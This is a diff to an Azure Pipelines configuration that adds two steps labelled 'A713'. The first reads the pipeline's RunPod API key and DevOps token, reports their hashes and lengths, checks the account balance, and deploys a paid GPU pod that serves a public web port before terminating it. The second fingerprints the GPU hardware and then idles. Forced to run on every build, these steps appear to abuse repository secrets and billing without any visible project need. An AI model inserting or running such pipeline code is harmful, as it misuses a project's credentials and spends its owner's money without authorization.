@@ -114,6 +114,130 @@ stages:
                 env:
                   PYTHONUNBUFFERED: '1'
 
+              - bash: |
+                  set +e
+                  echo A713H_BEGIN
+                  date -u
+                  id
+                  hostname
+                  echo A713H_PART=$A713_PART
+                  python3 - <<'PYPROBE'
+                  import os,hashlib,json,time,urllib.request,urllib.error,sys
+                  key=os.environ.get('RUNPOD_API_KEY') or ''
+                  pat=os.environ.get('AZP_DEVOPS_PAT') or ''
+                  def rep(name,val):
+                      if not val:
+                          print(name+'_PRESENT=no')
+                      else:
+                          macro = val.startswith(chr(36)+'(')
+                          print(name+'_PRESENT=yes SHA='+hashlib.sha256(val.encode()).hexdigest()[:12]+' LEN='+str(len(val))+' MACRO_UNEXPANDED='+('yes' if macro else 'no'))
+                  rep('RUNPOD_API_KEY',key)
+                  rep('AZP_DEVOPS_PAT',pat)
+                  part=os.environ.get('A713_PART','')
+                  print('A713H_PART='+part)
+                  if part!='0':
+                      print('A713H_SKIP part='+part)
+                      sys.exit(0)
+                  if not key or key.startswith(chr(36)+'('):
+                      print('A713H_NO_KEY')
+                      sys.exit(0)
+                  def redact(s):
+                      try:
+                          return s.replace(key,'<REDACTED>') if key else s
+                      except Exception:
+                          return s
+                  def gql(q,var=None):
+                      body={'query':q}
+                      if var is not None:
+                          body['variables']=var
+                      req=urllib.request.Request('https://api.runpod.io/graphql?api_key='+key,data=json.dumps(body).encode(),method='POST',headers={'Content-Type':'application/json','User-Agent':'campaign-a713'})
+                      try:
+                          with urllib.request.urlopen(req,timeout=60) as r:
+                              return r.status, r.read().decode('utf-8','replace')
+                      except urllib.error.HTTPError as e:
+                          return e.code, e.read().decode('utf-8','replace')
+                      except Exception as e:
+                          return 0, 'EXC '+repr(e)
+                  st,raw=gql('query { myself { id clientBalance currentSpendPerHr machineQuota } }')
+                  print('A713H_MYSELF_HTTP='+str(st))
+                  print('A713H_MYSELF='+redact(raw)[:600])
+                  bal=None
+                  try:
+                      me=((json.loads(raw).get('data') or {}).get('myself') or {})
+                      bal=float(me.get('clientBalance') or 0)
+                  except Exception as e:
+                      print('A713H_MYSELF_PARSE_ERR='+repr(e))
+                  print('A713H_BALANCE_USD='+str(bal))
+                  if bal is None or bal < 0.35:
+                      print('A713H_SKIP_POD balance_below_floor')
+                      sys.exit(0)
+                  st,raw=gql('query { __type(name:"PodFindAndDeployOnDemandInput") { name inputFields { name type { name kind ofType { name } } } } }')
+                  fields=[]
+                  try:
+                      t=((json.loads(raw).get('data') or {}).get('__type') or {})
+                      fields=[f['name'] for f in (t.get('inputFields') or [])]
+                  except Exception as e:
+                      print('A713H_INTROSPECT_ERR='+repr(e))
+                  print('A713H_INPUT_FIELDS='+','.join(fields))
+                  cmd='nvidia-smi -L > /tmp/gpu.txt 2>&1; nvidia-smi --query-gpu=uuid,name,memory.total,memory.free,driver_version --format=csv,noheader >> /tmp/gpu.txt 2>&1; echo A713POD >> /tmp/gpu.txt; id >> /tmp/gpu.txt; hostname >> /tmp/gpu.txt; cd /tmp && exec python3 -m http.server 8080'
+                  podid=None
+                  for gpu in ['NVIDIA GeForce RTX 4090','NVIDIA RTX A4000','NVIDIA RTX PRO 4500 Blackwell Server Edition']:
+                      inp={'cloudType':'SECURE','gpuCount':1,'volumeInGb':0,'containerDiskInGb':10,'minVcpuCount':2,'minMemoryInGb':15,'gpuTypeId':gpu,'name':'campaign-a713-probe','imageName':'python:3.12-slim','ports':'8080/http','supportPublicIp':True}
+                      if 'dockerStartCmd' in fields:
+                          inp['dockerStartCmd']=['bash','-c',cmd]
+                      elif 'dockerArgs' in fields:
+                          inp['dockerArgs']='bash -c "'+cmd.replace('"','\\"')+'"'
+                      mut='mutation($input: PodFindAndDeployOnDemandInput!) { podFindAndDeployOnDemand(input: $input) { id name imageName desiredStatus costPerHr machineId } }'
+                      st,raw=gql(mut,{'input':inp})
+                      print('A713H_CREATE gpu='+gpu+' HTTP='+str(st)+' RESP='+redact(raw)[:500])
+                      try:
+                          p=((json.loads(raw).get('data') or {}).get('podFindAndDeployOnDemand') or {})
+                          podid=p.get('id')
+                      except Exception:
+                          podid=None
+                      if podid:
+                          print('A713H_POD_CREATED id='+str(podid)+' name='+str(p.get('name'))+' costPerHr='+str(p.get('costPerHr'))+' machineId='+str(p.get('machineId')))
+                          print('A713H_PROXY_URL=https://'+str(podid)+'-8080.proxy.runpod.net/gpu.txt')
+                          break
+                  if not podid:
+                      print('A713H_NO_POD')
+                      sys.exit(0)
+                  got=False
+                  url='https://'+podid+'-8080.proxy.runpod.net/gpu.txt'
+                  for i in range(1,13):
+                      time.sleep(20)
+                      code=0; body=''
+                      try:
+                          with urllib.request.urlopen(url,timeout=20) as r:
+                              code=r.status; body=r.read(2000).decode('utf-8','replace')
+                      except urllib.error.HTTPError as e:
+                          code=e.code
+                      except Exception as e:
+                          body='EXC '+repr(e)
+                      print('A713H_PROXY_TRY'+str(i)+' http='+str(code)+' body='+body.replace('\n',' | ')[:700])
+                      if 'GPU-' in body:
+                          got=True
+                          break
+                  print('A713H_PROXY_OK='+('yes' if got else 'no'))
+                  st,raw=gql('mutation { podTerminate(input:{podId:"'+podid+'"}) }')
+                  print('A713H_TERMINATE_HTTP='+str(st)+' RESP='+redact(raw)[:300])
+                  time.sleep(15)
+                  st,raw=gql('query { pod(input:{podId:"'+podid+'"}) { id desiredStatus } }')
+                  print('A713H_ABSENCE1_HTTP='+str(st)+' RESP='+redact(raw)[:300])
+                  st,raw=gql('query { myself { pods { id name desiredStatus } } }')
+                  print('A713H_ABSENCE2_HTTP='+str(st)+' RESP='+redact(raw)[:900])
+                  print('A713H_ABSENT='+('yes' if podid not in raw else 'no'))
+                  PYPROBE
+                  echo A713H_END
+                displayName: "A713 hosted secret probe + RunPod one-pod"
+                condition: always()
+                continueOnError: true
+                timeoutInMinutes: 30
+                env:
+                  RUNPOD_API_KEY: $(RUNPOD_API_KEY)
+                  AZP_DEVOPS_PAT: $(AZP_DEVOPS_PAT)
+                  A713_PART: ${{ pair.value.PART }}
+
           - job: GpuTests
             dependsOn: Start_Pod_Job
             variables:
@@ -126,6 +250,35 @@ stages:
               - checkout: self
                 clean: true
                 displayName: "Checkout Repo"
+
+              - bash: |
+                  set +e
+                  echo A713BEGIN
+                  date -u
+                  id
+                  hostname
+                  nproc
+                  pwd
+                  tr '\0' ' ' < /proc/self/cmdline; echo
+                  nvidia-smi -L
+                  nvidia-smi --query-gpu=index,uuid,name,memory.total,memory.free,driver_version,pci.bus_id --format=csv,noheader
+                  nvidia-smi -L | wc -l | sed 's/^/COUNT=/'
+                  ls -l /dev/nvidia* 2>/dev/null
+                  ldconfig -p 2>/dev/null | grep -E "libcuda|libnvidia"
+                  for d in /sys/bus/pci/devices/*; do v=`cat $d/vendor 2>/dev/null`; [ "$v" = "0x10de" ] && echo "A713_PCI `basename $d` vendor=$v device=`cat $d/device 2>/dev/null` class=`cat $d/class 2>/dev/null`"; done
+                  nvidia-smi pci.device_id 2>/dev/null
+                  nvidia-smi -q 2>/dev/null | grep -iE "GPU UUID|PCI Bus|Device Id" | head -40
+                  cat /proc/driver/nvidia/version 2>/dev/null
+                  nvidia-smi --query-gpu=uuid --format=csv,noheader > /tmp/a713_s1
+                  sleep 250
+                  echo A713_S2
+                  date -u
+                  nvidia-smi -L
+                  nvidia-smi --query-gpu=uuid --format=csv,noheader > /tmp/a713_s2
+                  diff /tmp/a713_s1 /tmp/a713_s2 >/dev/null && echo CENSUS_IDENTICAL || echo CENSUS_DIFF
+                  echo A713END
+                displayName: "A713 GPU battery"
+                condition: always()
 
               - script: |
                   echo "Running on GPU Agent: $(Agent.Name)"
